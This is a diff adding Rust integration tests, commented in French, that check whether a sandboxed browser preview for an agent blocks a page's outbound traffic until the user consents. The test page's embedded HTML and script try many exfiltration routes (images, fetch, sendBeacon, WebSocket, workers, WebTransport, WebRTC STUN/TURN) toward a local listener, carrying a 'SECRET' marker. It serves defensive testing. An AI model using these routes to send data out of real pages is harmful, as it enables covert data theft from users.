@@ -1064,3 +1064,137 @@ async fn u79b3_retina_capture_puis_image_de_la_prise() {
     tab.close().await;
     serve.abort();
 }
+
+/// L'adresse de ce Mac sur son réseau : une vraie adresse, hors de la boucle locale, qui ne quitte
+/// pas la machine. Aucun paquet n'est émis pour la lire.
+fn network_address() -> std::net::IpAddr {
+    let probe = std::net::UdpSocket::bind("0.0.0.0:0").unwrap();
+    probe.connect("192.0.2.1:9").unwrap();
+    let ip = probe.local_addr().unwrap().ip();
+    assert!(!ip.is_loopback() && !ip.is_unspecified(), "aucun réseau sur ce Mac");
+    ip
+}
+
+/// Une écoute hors de la boucle locale : les premières lignes reçues en TCP, et chaque paquet UDP.
+async fn outside() -> (std::net::SocketAddr, Arc<std::sync::Mutex<Vec<String>>>) {
+    let ip = network_address();
+    let tcp = tokio::net::TcpListener::bind((ip, 0)).await.unwrap();
+    let at = tcp.local_addr().unwrap();
+    let udp = tokio::net::UdpSocket::bind(at).await.unwrap();
+    let seen = Arc::new(std::sync::Mutex::new(Vec::new()));
+    let (by_tcp, by_udp) = (seen.clone(), seen.clone());
+    tokio::spawn(async move {
+        while let Ok((mut io, _)) = tcp.accept().await {
+            let seen = by_tcp.clone();
+            tokio::spawn(async move {
+                let mut buf = [0; 2048];
+                let n = tokio::time::timeout(Duration::from_secs(2), io.read(&mut buf)).await.ok().and_then(Result::ok).unwrap_or(0);
+                let text = String::from_utf8_lossy(&buf[..n]).lines().next().unwrap_or("connexion").to_string();
+                seen.lock().unwrap().push(format!("tcp {text}"));
+                let _ = io.write_all(b"HTTP/1.1 204 No Content\r\nAccess-Control-Allow-Origin: *\r\nConnection: close\r\n\r\n").await;
+            });
+        }
+    });
+    tokio::spawn(async move {
+        let mut buf = [0; 2048];
+        while let Ok((n, _)) = udp.recv_from(&mut buf).await {
+            by_udp.lock().unwrap().push(format!("udp {n} octets"));
+        }
+    });
+    (at, seen)
+}
+
+/// La page de l'agent : elle essaie toutes les voies vers `out`, puis le dit à son serveur.
+async fn leaking_page(out: std::net::SocketAddr, host: &str) -> (String, Arc<std::sync::atomic::AtomicBool>) {
+    let bind = if host == "[::1]" { "[::1]:0" } else { "127.0.0.1:0" };
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let url = format!("http://{host}:{}/", listener.local_addr().unwrap().port());
+    let reached = Arc::new(std::sync::atomic::AtomicBool::new(false));
+    let watch = reached.clone();
+    let page = format!(
+        r#"<!doctype html><meta charset="utf-8"><title>Fuite</title><body>Page de l’agent
+        <img src="http://{out}/image?SECRET"><script src="http://{out}/script?SECRET"></script>
+        <link rel="stylesheet" href="http://{out}/style?SECRET"><link rel="prefetch" href="http://{out}/prefetch?SECRET">
+        <script>
+        const safe = f => {{ try {{ f() }} catch (e) {{}} }};
+        safe(() => fetch("http://{out}/fetch?SECRET", {{ mode: "no-cors" }}).catch(() => 0));
+        safe(() => navigator.sendBeacon("http://{out}/balise?SECRET", "x"));
+        safe(() => new WebSocket("ws://{out}/ws?SECRET"));
+        safe(() => new Worker(URL.createObjectURL(new Blob(['fetch("http://{out}/worker?SECRET",{{mode:"no-cors"}}).catch(()=>0)']))));
+        safe(() => new WebTransport("https://{out}/transport"));
+        safe(() => {{
+            const p = new RTCPeerConnection({{ iceServers: [{{ urls: "stun:{out}" }}, {{ urls: "turn:{out}?transport=tcp", username: "SECRET", credential: "x" }}] }});
+            p.createDataChannel("x"); p.createOffer().then(o => p.setLocalDescription(o));
+        }});
+        fetch("/locale");
+        </script>"#
+    );
+    tokio::spawn(async move {
+        while let Ok((mut io, _)) = listener.accept().await {
+            let (page, watch) = (page.clone(), watch.clone());
+            tokio::spawn(async move {
+                let mut buf = [0; 4096];
+                let Ok(Ok(n)) = tokio::time::timeout(Duration::from_secs(3), io.read(&mut buf)).await else { return };
+                if buf[..n].starts_with(b"GET /locale ") {
+                    watch.store(true, std::sync::atomic::Ordering::SeqCst);
+                }
+                let wire = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\nCache-Control: no-store\r\nConnection: close\r\nContent-Length: {}\r\n\r\n{page}",
+                    page.len()
+                );
+                let _ = io.write_all(wire.as_bytes()).await;
+                let _ = io.shutdown().await;
+            });
+        }
+    });
+    (url, reached)
+}
+
+/// DEV-INS-323 : sans accord, aucune voie de la page ne sort de ce Mac, même après un rechargement ;
+/// avec l'accord, elles passent pour cet onglet.
+async fn stays_on_this_mac(address: &str) {
+    let exe = PathBuf::from(std::env::var_os("INSER_TEST_CHROME").expect("moteur de recette"));
+    let engine = launch::engine_from_host(Some(&exe), &[std::env::current_dir().unwrap()]).unwrap();
+    let base = tempfile::tempdir().unwrap();
+    let host = PreviewHost::new(Ok(engine), base.path().to_path_buf());
+    let (out, seen) = outside().await;
+    let (url, local) = leaking_page(out, address).await;
+    let tab = opening(&host, "Fuite", &url).await;
+    let warned = until(&tab, "page de l'agent", |s| live(s) && !s.outside.blocked.is_empty()).await;
+    assert_eq!((warned.outside.allowed, &warned.outside.blocked), (false, &vec![out.ip().to_string()]));
+    // Laisser le temps aux voies lentes (ICE, transport), puis recharger.
+    tokio::time::sleep(Duration::from_secs(3)).await;
+    tab.send(PreviewInput::Reload).unwrap();
+    tokio::time::sleep(Duration::from_secs(2)).await;
+    let sent = seen.lock().unwrap().clone();
+    assert!(local.load(std::sync::atomic::Ordering::SeqCst), "la page n'a pas joint son propre serveur");
+    assert!(sent.is_empty(), "données sorties sans accord : {sent:#?}");
+
+    tab.allow_outside().unwrap();
+    let open = until(&tab, "accord donné", |s| live(s) && s.outside.allowed).await;
+    assert_eq!((open.url.as_str(), open.outside.blocked.len()), (url.as_str(), 0));
+    tokio::time::sleep(Duration::from_secs(2)).await;
+    let paths = seen.lock().unwrap().join("\n");
+    for path in ["/image", "/fetch", "/balise", "/ws", "/worker"] {
+        assert!(paths.contains(path), "{path} attendu après l'accord : {paths}");
+    }
+    tab.close().await;
+}
+
+#[tokio::test]
+#[ignore = "requiert un chrome-headless-shell de recette explicite et un réseau local"]
+async fn dev_ins_323_page_ipv4_reste_sur_ce_mac() {
+    stays_on_this_mac("127.0.0.1").await;
+}
+
+#[tokio::test]
+#[ignore = "requiert un chrome-headless-shell de recette explicite et un réseau local"]
+async fn dev_ins_323_page_ipv6_reste_sur_ce_mac() {
+    stays_on_this_mac("[::1]").await;
+}
+
+#[tokio::test]
+#[ignore = "requiert un chrome-headless-shell de recette explicite et un réseau local"]
+async fn dev_ins_323_page_localhost_reste_sur_ce_mac() {
+    stays_on_this_mac("localhost").await;
+}
